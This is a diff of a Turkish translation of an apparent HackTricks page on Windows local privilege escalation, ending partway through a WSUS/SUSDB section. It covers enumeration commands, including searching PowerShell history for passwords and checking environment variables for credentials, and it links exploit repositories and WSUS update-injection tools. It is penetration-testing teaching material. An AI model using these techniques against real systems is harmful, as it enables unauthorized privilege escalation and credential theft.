@@ -1,16 +1,16 @@
-# Windows Yerel Yetki Yükseltme
+# <span class="translation-source-anchor" id="windows-local-privilege-escalation"></span>Windows Yerel Ayrıcalık Yükseltme
 
 {{#include ../../banners/hacktricks-training.md}}
 
-### **Windows'ta yerel yetki yükseltme vektörlerini aramak için en iyi araç:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
+### <span class="translation-source-anchor" id="best-tool-to-look-for-windows-local-privilege-escalation-vectors-winpeas"></span>**Windows yerel ayrıcalık yükseltme yollarını bulmak için en iyi araç:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
 
-Bu sayfada, temel nitelikteki çeşitli kılavuzlardan alınan genel Windows yetki yükseltme metodolojisi bir araya getirilmiştir.<sup>[[1]](#references)[[3]](#references)[[6]](#references)[[7]](#references)[[8]](#references)[[11]](#references)</sup> Uygulamalı enumerasyon akışında topluluk atölyelerinden ve kontrol listelerinden de yararlanılmıştır.<sup>[[4]](#references)[[9]](#references)[[10]](#references)</sup> Tarihsel saldırı materyalleri arasında Windows yetki yükseltme konulu DerbyCon sunumu da yer alır.<sup>[[5]](#references)</sup>
+Bu sayfa, çeşitli temel kılavuzlardaki genel Windows ayrıcalık yükseltme yöntemlerini bir araya getiriyor.<sup>[[1]](#references)[[3]](#references)[[6]](#references)[[7]](#references)[[8]](#references)[[11]](#references)</sup> Uygulamalı numaralandırma akışı, topluluk atölyelerinden ve kontrol listelerinden de yararlanıyor.<sup>[[4]](#references)[[9]](#references)[[10]](#references)</sup> Tarihî saldırı materyalleri arasında Windows ayrıcalık yükseltme konulu DerbyCon sunumu da yer alıyor.<sup>[[5]](#references)</sup>
 
-Kısa bir gözden geçirme için [yerel yetki yükseltme kontrol listesini](../checklist-windows-privilege-escalation.md) kullanın.
+Kısa bir gözden geçirme için [yerel ayrıcalık yükseltme kontrol listesini](../checklist-windows-privilege-escalation.md) kullanın.
 
-## Windows Hakkında Temel Bilgiler
+## <span class="translation-source-anchor" id="initial-windows-theory"></span>Windows'a Giriş Kuramı
 
-### Erişim Belirteçleri
+### <span class="translation-source-anchor" id="access-tokens"></span>Erişim Belirteçleri
 
 **Windows erişim belirteçlerinin ne olduğunu bilmiyorsanız devam etmeden önce şu sayfayı okuyun:**
 
@@ -19,27 +19,27 @@ Kısa bir gözden geçirme için [yerel yetki yükseltme kontrol listesini](../c
 access-tokens.md
 {{#endref}}
 
-### ACL'ler - DACL'ler/SACL'ler/ACE'ler
+### <span class="translation-source-anchor" id="acls---daclssaclsaces"></span>ACL'ler - DACL'ler/SACL'ler/ACE'ler
 
-**ACL'ler - DACL'ler/SACL'ler/ACE'ler hakkında daha fazla bilgi için şu sayfaya bakın:**
+**ACL'ler - DACL'ler/SACL'ler/ACE'ler hakkında daha fazla bilgi için şu sayfaya göz atın:**
 
 
 {{#ref}}
 acls-dacls-sacls-aces.md
 {{#endref}}
 
-### Bütünlük Düzeyleri
+### <span class="translation-source-anchor" id="integrity-levels"></span>Bütünlük Düzeyleri
 
-**Windows'ta bütünlük düzeylerinin ne olduğunu bilmiyorsanız devam etmeden önce şu sayfayı okuyun:**
+**Windows'taki bütünlük düzeylerinin ne olduğunu bilmiyorsanız devam etmeden önce şu sayfayı okuyun:**
 
 
 {{#ref}}
 integrity-levels.md
 {{#endref}}
 
-## Windows Güvenlik Denetimleri
+## <span class="translation-source-anchor" id="windows-security-controls"></span>Windows Güvenlik Denetimleri
 
-Windows'ta **sistemi enumere etmenizi**, yürütülebilir dosyaları çalıştırmanızı ve hatta **faaliyetlerinizin tespit edilmesini** engelleyebilecek çeşitli unsurlar vardır. Yetki yükseltme enumerasyonuna başlamadan önce aşağıdaki **sayfayı** **okuyup** tüm bu **savunma mekanizmalarını** **enumere etmelisiniz**:
+Windows'ta **sistemi numaralandırmanızı**, yürütülebilir dosyaları çalıştırmanızı engelleyebilecek, hatta **faaliyetlerinizi tespit edebilecek** çeşitli unsurlar vardır. Ayrıcalık yükseltme numaralandırmasına başlamadan önce aşağıdaki **sayfayı** **okumalı** ve tüm bu **savunma** **mekanizmalarını** **numaralandırmalısınız** :
 
 
 {{#ref}}
@@ -52,31 +52,31 @@ Fiziksel erişim, çevrimdışı bir UEFI NVRAM düzenlemesini önyükleme önce
 ../../hardware-physical-access/firmware-analysis/uefi-ifr-nvram-security-setting-patching.md
 {{#endref}}
 
-### Admin Protection / UIAccess Sessiz Yetki Yükseltme
+### <span class="translation-source-anchor" id="admin-protection--uiaccess-silent-elevation"></span>Yönetici Koruması / UIAccess sessiz yükseltme
 
-`RAiLaunchAdminProcess` üzerinden başlatılan UIAccess işlemleri, AppInfo güvenli yol kontrolleri atlandığında istem göstermeden High IL düzeyine ulaşmak için kötüye kullanılabilir. Özel UIAccess/Admin Protection atlatma iş akışına buradan bakın:
+`RAiLaunchAdminProcess` aracılığıyla başlatılan UIAccess süreçleri, AppInfo güvenli yol denetimleri atlandığında istem göstermeden Yüksek IL düzeyine ulaşmak için kötüye kullanılabilir. UIAccess/Yönetici Koruması atlatma iş akışına özel sayfaya buradan göz atın:
 
 {{#ref}}
 uiaccess-admin-protection-bypass.md
 {{#endref}}
 
-Secure Desktop erişilebilirlik kayıt defteri yayılımı, rastgele bir SYSTEM kayıt defteri yazma işlemi (RegPwn) için kötüye kullanılabilir:<sup>[[18]](#references)</sup>
+Güvenli Masaüstü erişilebilirlik kayıt defteri yayılımı, SYSTEM düzeyinde keyfî kayıt defteri yazma işlemi (RegPwn) için kötüye kullanılabilir:<sup>[[18]](#references)</sup>
 
 {{#ref}}
 secure-desktop-accessibility-registry-propagation-regpwn.md
 {{#endref}}
 
-Güncel Windows sürümlerinde, ayrıcalıklı yerel NTLM kimlik doğrulamasının yeniden kullanılan bir SMB TCP bağlantısı üzerinden yansıtıldığı **SMB rastgele port** LPE yolu da sunulmuştur:
+Yeni Windows derlemelerinde, ayrıcalıklı yerel NTLM kimlik doğrulamasının yeniden kullanılan bir SMB TCP bağlantısı üzerinden yansıtıldığı **keyfî bağlantı noktalı SMB** LPE yolu da ortaya çıktı:
 
 {{#ref}}
 local-ntlm-reflection-via-smb-arbitrary-port.md
 {{#endref}}
 
-## Sistem Bilgileri
+## <span class="translation-source-anchor" id="system-info"></span>Sistem Bilgileri
 
-Mevcut bir PowerShell oturumundan yerel envanter çıkarmak için [Windows Enumeration with .NET](../basic-powershell-for-pentesters/dotnet-enumeration.md) sayfasına bakın. Bu örnekler, ayrı enumerasyon çalıştırılabilir dosyaları başlatmadan aşağıdaki kontrolleri tamamlar.
+Mevcut bir PowerShell oturumundan yerel envanter çıkarmak için [.NET ile Windows Numaralandırma](../basic-powershell-for-pentesters/dotnet-enumeration.md) sayfasına bakın. Bu örnekler, ayrı numaralandırma yürütülebilir dosyaları başlatmadan aşağıdaki denetimleri tamamlar.
 
-### Sürüm bilgilerini enumere etme
+### <span class="translation-source-anchor" id="version-info-enumeration"></span>Sürüm bilgilerini numaralandırma
 
 Windows sürümünde bilinen bir güvenlik açığı olup olmadığını kontrol edin (uygulanan yamaları da kontrol edin).
 
@@ -93,9 +93,9 @@ Get-WmiObject -query 'select * from win32_quickfixengineering' | foreach {$_.hot
 Get-Hotfix -description "Security update" #List only "Security Update" patches
 ```
 
-### Sürüm Exploitleri
+### <span class="translation-source-anchor" id="version-exploits"></span>Sürüm Açıkları
 
-Microsoft güvenlik açıkları hakkında ayrıntılı bilgi aramak için bu [site](https://msrc.microsoft.com/update-guide/vulnerability) kullanışlıdır. Bu veritabanında 4.700'den fazla güvenlik açığı bulunur; bu da Windows ortamının sunduğu **muazzam saldırı yüzeyini** gösterir.
+Microsoft güvenlik açıkları hakkında ayrıntılı bilgi aramak için bu [site](https://msrc.microsoft.com/update-guide/vulnerability) kullanışlıdır. Bu veritabanında 4.700'den fazla güvenlik açığı bulunur ve Windows ortamlarının **muazzam bir saldırı yüzeyi** sunduğunu gösterir.
 
 **Sistemde**
 
@@ -103,24 +103,24 @@ Microsoft güvenlik açıkları hakkında ayrıntılı bilgi aramak için bu [si
 - _post/multi/recon/local_exploit_suggester_
 - [_watson_](https://github.com/rasta-mouse/Watson)
 - [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) _(Winpeas, watson'ı içerir)_
-- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) — işletim sistemi derlemesini, yüklü güncellemeleri ve olası ilgili güvenlik duyurularını listeler; bir sonucu uygulanabilir kabul etmeden önce tam ürünü ve yerine geçen güncellemeleri doğrulayın.
+- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) — işletim sistemi derlemesini, yüklü güncelleştirmeleri ve seçili olası güvenlik bültenlerini listeler; bir sonucu geçerli kabul etmeden önce tam ürün ve yerine geçen güncelleştirmeleri doğrulayın.
 
-Sürüme özgü bir yerel exploit için işletim sistemi mimarisinin yanı sıra **çalışan işlemin mimarisini** de kontrol edin. 64 bit Windows'ta 32 bit bir işlem [WOW64 dosya sistemi yönlendirmesine](https://learn.microsoft.com/en-us/windows/win32/winprog64/file-system-redirector) tabidir: `%windir%\System32` genellikle 32 bit sistem dizinine yönlendirilirken `%windir%\Sysnative`, işlemin yerel sistem dizinine erişmesini sağlar. Bu takma ad 64 bit bir işlem için kullanılamaz. İşletim sistemi derlemesi veya eksik KB adayı, açığın istismar edilebilir olduğunu kanıtlamaz; çalışan derlemeyi, yüklü olan veya onun yerine geçen güncellemeyi, işlem mimarisini ve exploit ön koşullarını, ilgili soruna ait [Microsoft güvenlik bülteniyle](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2016/ms16-032) karşılaştırın.
+Sürüme özgü yerel bir açıktan yararlanmak için, işletim sistemi mimarisinin yanı sıra **çalışan işlemin mimarisini** de kontrol edin. 64 bit Windows'ta, 32 bit bir işlem [WOW64 dosya sistemi yönlendirmesine](https://learn.microsoft.com/en-us/windows/win32/winprog64/file-system-redirector) tabidir: `%windir%\System32` genellikle 32 bit sistem dizinine karşılık gelir, `%windir%\Sysnative` ise bu işlemin yerel sistem dizinine erişmesini sağlar. Bu takma ad 64 bit işlemlerde kullanılamaz. Bir işletim sistemi derlemesi veya eksik KB adayı, açıktan yararlanılabileceğini kanıtlamaz; çalışan derlemeyi, yüklü ya da onun yerini alan güncelleştirmeyi, işlem mimarisini, ve açıkla ilgili önkoşulları, söz konusu sorun için yayımlanan [Microsoft güvenlik bülteniyle](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2016/ms16-032) karşılaştırın.
 
-Hizmet belleği bozulmasına dair bir örnek için [istemci tarafından kontrol edilen MIDI paylaşımlı bellek halkası ofsetlerine](../../binary-exploitation/array-indexing.md#client-controlled-shared-memory-ring-positions) bakın. Yayımlanan stack ofsetleri yalnızca test edilen derleme için geçerlidir; `LOCAL SERVICE` düzeyine ulaşmak, daha sonra `SYSTEM` düzeyine yükselten [SeImpersonate/EfsPotato](roguepotato-and-printspoofer.md) adımından farklıdır.<sup>[[44]](#references)</sup>
+Hizmet belleği bozulması örneği için [istemcinin denetlediği MIDI paylaşımlı bellek halkası uzaklıklarına](../../binary-exploitation/array-indexing.md#client-controlled-shared-memory-ring-positions) bakın. Yayımlanan yığın uzaklıkları yalnızca test edilen derleme için geçerlidir; `LOCAL SERVICE` düzeyine ulaşmak, `SYSTEM` düzeyine geçişteki sonraki [SeImpersonate/EfsPotato](roguepotato-and-printspoofer.md) adımından farklıdır.<sup>[[44]](#references)</sup>
 
 **Sistem bilgileriyle yerel olarak**
 
 - [https://github.com/AonCyberLabs/Windows-Exploit-Suggester](https://github.com/AonCyberLabs/Windows-Exploit-Suggester)
 - [https://github.com/bitsadmin/wesng](https://github.com/bitsadmin/wesng)
 
-**Exploit'lerin GitHub depoları:**
+**Açıklara ilişkin GitHub depoları:**
 
 - [https://github.com/nomi-sec/PoC-in-GitHub](https://github.com/nomi-sec/PoC-in-GitHub)
 - [https://github.com/abatchy17/WindowsExploits](https://github.com/abatchy17/WindowsExploits)
 - [https://github.com/SecWiki/windows-kernel-exploits](https://github.com/SecWiki/windows-kernel-exploits)
 
-### Ortam
+### <span class="translation-source-anchor" id="environment"></span>Ortam
 
 Ortam değişkenlerinde kayıtlı herhangi bir kimlik bilgisi/Juicy bilgisi var mı?
 
@@ -130,7 +130,7 @@ dir env:
 Get-ChildItem Env: | ft Key,Value -AutoSize
 ```
 
-### PowerShell Geçmişi
+### <span class="translation-source-anchor" id="powershell-history"></span>PowerShell Geçmişi
 
 ```bash
 ConsoleHost_history #Find the PATH where is saved
@@ -142,11 +142,11 @@ cat (Get-PSReadlineOption).HistorySavePath
 cat (Get-PSReadlineOption).HistorySavePath | sls passw
 ```
 
-Yazılabilir bir [PowerShell profili](../basic-powershell-for-pentesters/#powershell-profile-startup-injection), başlangıçta kod yürütmeye yönelik ayrı bir fırsattır; bunu yetki yükseltme olarak değerlendirmeden önce daha ayrıcalıklı bir kullanıcının bu profili gerçekten yükleyip yüklemediğini kontrol edin.
+Yazılabilir bir [PowerShell profili](../basic-powershell-for-pentesters/#powershell-profile-startup-injection) ayrı bir başlangıçta çalıştırma ipucudur; bunu ayrıcalık yükseltme olarak değerlendirmeden önce daha ayrıcalıklı bir kullanıcının bu profili gerçekten yükleyip yüklemediğini kontrol edin.
 
-### PowerShell Transkript dosyaları
+### <span class="translation-source-anchor" id="powershell-transcript-files"></span>PowerShell Transkript Dosyaları
 
-Bunu nasıl etkinleştireceğinizi [https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/](https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/) adresinden öğrenebilirsiniz.
+Bunu nasıl etkinleştireceğinizi [https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/](https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/) bölümünde öğrenebilirsiniz
 
 ```bash
 #Check is enable in the registry
@@ -161,13 +161,13 @@ Start-Transcript -Path "C:\transcripts\transcript0.txt" -NoClobber
 Stop-Transcript
 ```
 
-`C:\Transcripts` yalnızca bir örnektir. [PowerShell transcription policy](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_group_policy_settings#turn-on-powershell-transcription) normalde her kullanıcının Documents klasörüne yazar; ancak `OutputDirectory` ayarı veya `Start-Transcript -OutputDirectory`, dosyaları paylaşılan ya da gizli bir klasöre yönlendirebilir. Bir transkripti incelemeden önce etkin çıktı yolunu ve dosya ACL'sini kontrol edin: transkript, kimlik bilgileri dahil komut bağımsız değişkenlerini ve çıktıyı içerebilir. Okunabilir bir transkript, yalnızca içeriği kullanılabilir ve daha yüksek ayrıcalıklara sahip bir kimliği açığa çıkarıyorsa ve bu kimlik ilgili bağlamda oturum açabiliyorsa bir ipucudur.
+`C:\Transcripts` yalnızca bir örnektir. [PowerShell transkripsiyon ilkesi](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_group_policy_settings#turn-on-powershell-transcription) normalde her kullanıcının Belgeler klasörüne yazar, ancak bir `OutputDirectory` ayarı veya `Start-Transcript -OutputDirectory`, dosyaları paylaşılan ya da gizli bir klasöre yönlendirebilir. Bir transkripti incelemeden önce etkin çıktı yolunu ve dosya ACL'sini kontrol edin: transkript, kimlik bilgileri dâhil komut bağımsız değişkenleri ve çıktılar içerebilir. Okunabilir bir döküm, yalnızca içeriği kullanılabilir ve daha yüksek ayrıcalıklara sahip bir kimliği ortaya çıkarıyorsa ve bu kimlikle ilgili bağlamda oturum açılabiliyorsa bir ipucu niteliğindedir.
 
-### PowerShell Module Logging
+### <span class="translation-source-anchor" id="powershell-module-logging"></span>PowerShell Modül Günlüğü
 
-PowerShell pipeline yürütmelerinin ayrıntıları kaydedilir; buna yürütülen komutlar, komut çağrıları ve betiklerin bazı bölümleri dahildir. Ancak yürütme ayrıntılarının tamamı ve çıktı sonuçları kaydedilmeyebilir.
+PowerShell işlem hattı yürütmelerinin ayrıntıları; yürütülen komutları, komut çağrılarını ve betiklerin bazı bölümlerini kapsayacak şekilde kaydedilir. Ancak yürütmenin tüm ayrıntıları ve çıktı sonuçları kaydedilmeyebilir.
 
-Bunu etkinleştirmek için belgelerdeki "Transcript files" bölümündeki yönergeleri izleyin ve **"Powershell Transcription"** yerine **"Module Logging"** seçeneğini tercih edin.
+Bunu etkinleştirmek için belgelerdeki "Transcript files" (Döküm dosyaları) bölümündeki talimatları izleyin ve **"Powershell Transcription"** yerine **"Module Logging"** seçeneğini belirleyin.
 
 ```bash
 reg query HKCU\Software\Policies\Microsoft\Windows\PowerShell\ModuleLogging
@@ -176,15 +176,15 @@ reg query HKCU\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\Module
 reg query HKLM\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\ModuleLogging
 ```
 
-PowerShell günlüklerindeki son 15 olayı görüntülemek için şunu çalıştırabilirsiniz:
+PowerShell günlüklerindeki son 15 olayı görüntülemek için şu komutu çalıştırabilirsiniz:
 
 ```bash
 Get-WinEvent -LogName "windows Powershell" | select -First 15 | Out-GridView
 ```
 
-### PowerShell **Script Block Logging**
+### <span class="translation-source-anchor" id="powershell-script-block-logging"></span>PowerShell **Betik Bloğu Günlüğü**
 
-Script'in yürütülmesine ilişkin eksiksiz etkinlik ve içerik kaydı tutulur; böylece her kod bloğu çalışırken belgelenir. Bu süreç, her etkinliğin kapsamlı bir denetim izini korur ve adli incelemeler ile kötü amaçlı davranışların analizinde değer sağlar. Yürütme sırasında tüm etkinlikler belgelenerek süreç hakkında ayrıntılı bilgiler sunulur.
+Betik yürütmesinin tüm etkinlikleri ve içeriği eksiksiz biçimde kaydedilir; böylece her kod bloğu çalıştırılırken belgelenir. Bu süreç, adli incelemeler ve kötü amaçlı davranışların analizi için değerli olan, her etkinliğin kapsamlı bir denetim izini korur. Yürütme sırasında tüm etkinlikler belgelenerek sürece ilişkin ayrıntılı bilgiler sağlanır.
 
 ```bash
 reg query HKCU\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging
@@ -193,21 +193,21 @@ reg query HKCU\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\Script
 reg query HKLM\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging
 ```
 
-Script Block için loglama olayları, Windows Olay Görüntüleyicisi'nde şu yolda bulunabilir: **Uygulama ve Hizmet Günlükleri > Microsoft > Windows > PowerShell > Operational**.\
+Betik Bloğu günlük olayları, Windows Olay Görüntüleyicisi'nde şu yolda bulunabilir: **Uygulama ve Hizmet Günlükleri > Microsoft > Windows > PowerShell > Operational**.\
 Son 20 olayı görüntülemek için şunu kullanabilirsiniz:
 
 ```bash
 Get-WinEvent -LogName "Microsoft-Windows-Powershell/Operational" | select -first 20 | Out-Gridview
 ```
 
-### İnternet Ayarları
+### <span class="translation-source-anchor" id="internet-settings"></span>İnternet Ayarları
 
 ```bash
 reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
 reg query "HKLM\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
 ```
 
-### Sürücüler
+### <span class="translation-source-anchor" id="drives"></span>Sürücüler
 
 ```bash
 wmic logicaldisk get caption || fsutil fsinfo drives
@@ -217,25 +217,25 @@ Get-PSDrive | where {$_.Provider -like "Microsoft.PowerShell.Core\FileSystem"}| 
 
 ## WSUS
 
-Önceki yönergelerde risk şu şekilde özetlenmişti:
+Önceki kılavuz, riski şöyle özetlemişti:
 
-Güncellemeler http**S** yerine http kullanılarak isteniyorsa sistemi ele geçirebilirsiniz.
+Güncellemeler http**S** yerine http kullanılarak istenirse sistemi tehlikeye atabilirsiniz.
 
-HTTP WSUS endpoint'i, güncelleme metadata'sının ele geçirilmesi açısından incelenmesi gereken bir noktadır. Exploitation ayrıca istemcinin bu WSUS sunucusunu kullanmasına, saldırganın trafiği ele geçirebilmesine veya kontrol edebilmesine ve istemcinin güncelleme güveni ile yükleme politikasına bağlıdır. URL tek başına kod yürütüldüğünü göstermez. [Microsoft, WSUS metadata'sı için TLS kullanılmasını önerir](https://learn.microsoft.com/en-us/windows-server/administration/windows-server-update-services/deploy/2-configure-wsus).
+HTTP WSUS uç noktası, güncelleme meta verilerinin araya girilerek değiştirilmesi olasılığını incelemek için bir ipucudur. İstismar ayrıca istemcinin bu WSUS sunucusunu kullanıp kullanmadığına, saldırganın trafiği engelleyip engelleyemediğine veya kontrol edip edemediğine ve istemcinin güncellemelere ilişkin güven ve yükleme ilkelerine bağlıdır. URL tek başına kod yürütüldüğünü kanıtlamaz. [Microsoft, WSUS meta verileri için TLS kullanılmasını önerir](https://learn.microsoft.com/en-us/windows-server/administration/windows-server-update-services/deploy/2-configure-wsus).
 
-Ağda SSL kullanmayan bir WSUS güncellemesi olup olmadığını, cmd'de aşağıdaki komutu çalıştırarak kontrol etmeye başlayabilirsiniz:
+Ağda SSL kullanmayan bir WSUS güncellemesi olup olmadığını kontrol etmek için cmd'de şu komutu çalıştırarak başlayın:
 
 ```
 reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate /v WUServer
 ```
 
-Ya da PowerShell'de aşağıdakini:
+Ya da PowerShell'de şu komutu çalıştırın:
 
 ```
 Get-ItemProperty -Path HKLM:\Software\Policies\Microsoft\Windows\WindowsUpdate -Name "WUServer"
 ```
 
-Aşağıdakilerden biri gibi bir yanıt alırsanız:
+Şunlardan biri gibi bir yanıt alırsanız:
 
 ```bash
 HKEY_LOCAL_MACHINE\Software\Policies\Microsoft\Windows\WindowsUpdate
@@ -252,15 +252,15 @@ PSProvider   : Microsoft.PowerShell.Core\Registry
 
 Ve `HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate\AU /v UseWUServer` veya `Get-ItemProperty -Path hklm:\software\policies\microsoft\windows\windowsupdate\au -name "usewuserver"` değeri `1` ise.
 
-Orijinal uygulanabilirlik ifadesi şöyleydi:
+İlk uygulanabilirlik ifadesi şöyleydi:
 
-O hâlde **istismar edilebilir.** Son kayıt defteri değeri `0` ise WSUS girdisi yok sayılır.
+Bu durumda, **istismar edilebilir.** Son kayıt defteri değeri 0 ise WSUS girdisi yok sayılır.
 
-`UseWUServer` değeri `1` olduğunda Windows Update, yapılandırılmış intranet hizmetini kullanır. Bu, HTTP interception yolunun bir ön koşulunu doğrular; ancak interception'ın, kötü amaçlı güncellemelerin kabul edilmesinin veya yükseltilmiş yetkilerle kurulumun mümkün olduğunu kanıtlamaz. Değer `0` olduğunda, bu politikada yapılandırılmış WSUS endpoint'i seçilmez.
+`UseWUServer` `1` olduğunda, Windows Update yapılandırılmış intranet hizmetini kullanır. Bu, HTTP araya girme yolu için bir ön koşulu doğrular; ancak araya girmenin, kötü amaçlı güncellemelerin kabul edilmesinin veya yükseltilmiş ayrıcalıklarla yükleme yapılmasının mümkün olduğunu kanıtlamaz. `0` olduğunda, bu ilke söz konusu yapılandırılmış WSUS uç noktasını seçmez.
 
-Bu zafiyetleri istismar etmek için [Wsuxploit](https://github.com/pimps/wsuxploit) ve [pyWSUS ](https://github.com/GoSecure/pywsus) gibi araçları kullanabilirsiniz. Bunlar, SSL kullanmayan WSUS trafiğine 'sahte' güncellemeler enjekte etmek için kullanılan weaponized MiTM exploit script'leridir.
+Bu güvenlik açıklarından yararlanmak için şu araçları kullanabilirsiniz: [Wsuxploit](https://github.com/pimps/wsuxploit), [pyWSUS ](https://github.com/GoSecure/pywsus)— Bunlar, SSL kullanmayan WSUS trafiğine “sahte” güncellemeler enjekte etmek için silahlandırılmış MiTM istismar betikleridir.
 
-Araştırmayı burada okuyun:
+Araştırmayı buradan okuyun:
 
 {{#file}}
 CTX_WSUSpect_White_Paper (1).pdf
@@ -268,28 +268,28 @@ CTX_WSUSpect_White_Paper (1).pdf
 
 **WSUS CVE-2020-1013**
 
-[**Raporun tamamını burada okuyun**](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/).<sup>[[33]](#references)</sup>\
-Temel olarak bu, hatanın istismar ettiği açıktır:
+[**Raporun tamamını buradan okuyun**](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/).<sup>[[33]](#references)</sup>\
+Temel olarak bu, bu hatanın yararlandığı açıktır:
 
-> Yerel kullanıcı proxy ayarlarımızı değiştirebiliyorsak ve Windows Updates, Internet Explorer ayarlarında yapılandırılmış proxy'yi kullanıyorsa, kendi trafiğimizi dinlemek ve sistemimizde yükseltilmiş yetkili bir kullanıcı olarak kod çalıştırmak için [PyWSUS](https://github.com/GoSecure/pywsus)'u yerel olarak çalıştırabiliriz.
+> Yerel kullanıcı vekilimizi değiştirme gücümüz varsa ve Windows Güncellemeleri Internet Explorer ayarlarında yapılandırılan vekili kullanıyorsa, kendi trafiğimizi araya girerek yakalamak ve varlığımızda yükseltilmiş ayrıcalıklara sahip bir kullanıcı olarak kod çalıştırmak için [PyWSUS](https://github.com/GoSecure/pywsus)'u yerel olarak çalıştırabiliriz.
 >
-> Ayrıca, WSUS hizmeti geçerli kullanıcının ayarlarını kullandığından, o kullanıcının sertifika deposunu da kullanır. WSUS hostname'i için self-signed bir sertifika oluşturup bu sertifikayı geçerli kullanıcının sertifika deposuna eklersek hem HTTP hem de HTTPS WSUS trafiğini dinleyebiliriz. WSUS, sertifikada ilk kullanımda güven türü bir doğrulama uygulamak için HSTS benzeri mekanizmalar kullanmaz. Sunulan sertifika kullanıcı tarafından güvenilir bulunuyorsa ve doğru hostname'e sahipse hizmet tarafından kabul edilir.
+> Ayrıca, WSUS hizmeti geçerli kullanıcının ayarlarını kullandığından, kullanıcının sertifika deposunu da kullanır. WSUS ana bilgisayar adı için kendinden imzalı bir sertifika oluşturup bu sertifikayı geçerli kullanıcının sertifika deposuna eklersek, hem HTTP hem de HTTPS WSUS trafiğini araya girerek yakalayabiliriz. WSUS, sertifikada ilk kullanıma güven türünde bir doğrulama uygulamak için HSTS benzeri mekanizmalar kullanmaz. Sunulan sertifika kullanıcı tarafından güvenilir kabul ediliyorsa ve doğru ana bilgisayar adına sahipse, hizmet tarafından kabul edilir.
 
-Bu zafiyeti [**WSUSpicious**](https://github.com/GoSecure/wsuspicious) aracıyla (yayımlandığında) istismar edebilirsiniz.
+Bu güvenlik açığından [**WSUSpicious**](https://github.com/GoSecure/wsuspicious) aracıyla yararlanabilirsiniz (araç kullanıma sunulduğunda).
 
-### WSUS yöneticisinin kontrolündeki güncellemeler
+### <span class="translation-source-anchor" id="wsus-administrator-controlled-updates"></span>WSUS yöneticisinin denetimindeki güncellemeler
 
-Geçerli kimliğin bir WSUS sunucusunda güncellemeleri **yayımlayıp onaylayabildiği** durumlarda ayrı bir yol vardır. Sunucudaki `WSUS Administrators` grubunun etkin üyeliğini ve devredilmiş WSUS izinlerini kontrol edin, ardından onaylanan güncellemeyi alacak istemci bilgisayar grubunu belirleyin. [Microsoft, güncellemeleri onaylamak için WSUS Administrator ayrıcalıkları gerektiğini belirtir](https://learn.microsoft.com/en-us/powershell/module/updateservices/approve-wsusupdate) ve [yayımlama güven ilişkisini belgeler](https://learn.microsoft.com/en-us/previous-versions/windows/desktop/bb902479%28v%3Dvs.85%29): istemciler, yerel olarak yayımlanan içerik için kullanılan imzalama sertifikasına güvenmelidir. Bunu bir ayrıcalık yükseltme yolu olarak değerlendirmeden önce aday güncellemenin imzalandığını ve kabul edildiğini, hedef için geçerli olduğunu ve daha ayrıcalıklı bir bağlamda kurulduğunu doğrulayın. Tek başına bir HTTP `WUServer` değeri veya grup adı bu koşulların sağlandığını göstermez.
+Geçerli kimliğin bir WSUS sunucusunda güncellemeleri **yayımlayıp onaylayabildiği** ayrı bir yol da vardır. Sunucunun `WSUS Administrators` grubundaki etkin üyeliği ve devredilmiş WSUS izinlerini denetleyin, ardından onaylanmış bir güncellemeyi alacak istemci bilgisayar grubunu belirleyin. [Microsoft, güncellemeleri onaylamak için WSUS Administrator ayrıcalıkları gerektirir](https://learn.microsoft.com/en-us/powershell/module/updateservices/approve-wsusupdate), ve [yayımlama güven ilişkisini açıklar](https://learn.microsoft.com/en-us/previous-versions/windows/desktop/bb902479%28v%3Dvs.85%29): istemciler, yerel olarak yayımlanan içerik için kullanılan imzalama sertifikasına güvenmelidir. Bunu bir ayrıcalık yükseltme yolu olarak değerlendirmeden önce aday güncellemenin imzalandığını ve kabul edildiğini, hedef için geçerli olduğunu ve daha ayrıcalıklı bir bağlamda yüklendiğini doğrulayın. Tek başına bir HTTP `WUServer` değeri veya grup adı bu koşulların sağlandığını göstermez.
 
-### SUSDB özel güncelleme istismarı: `.txt`/`.esd` üzerinden imzasız payload'lar
+### <span class="translation-source-anchor" id="susdb-custom-update-abuse-unsigned-payloads-via-txtesd"></span>SUSDB özel güncelleme istismarı: `.txt`/`.esd` üzerinden imzasız yükler
 
-Bu, HTTP WSUS bağlantısını dinlemekten farklı bir güven sınırı ihlalidir: ön koşul, özel bir güncellemeyi yayımlamak ve onaylamak için **WSUS veritabanındaki (`SUSDB`) stored procedure'lere** yeterli erişime sahip olmaktır. Pratik bir erişim yolu, upstream WSUS bilgisayar hesabını `SUSDB` barındıran ayrı bir MSSQL sunucusuna relay etmektir. Kesin ön koşul dağıtıma bağlıdır; bu nedenle SQL administrator haklarını varsaymak yerine önce `EXECUTE` izinlerini listeleyin.<sup>[[38]](#references)[[39]](#references)</sup>
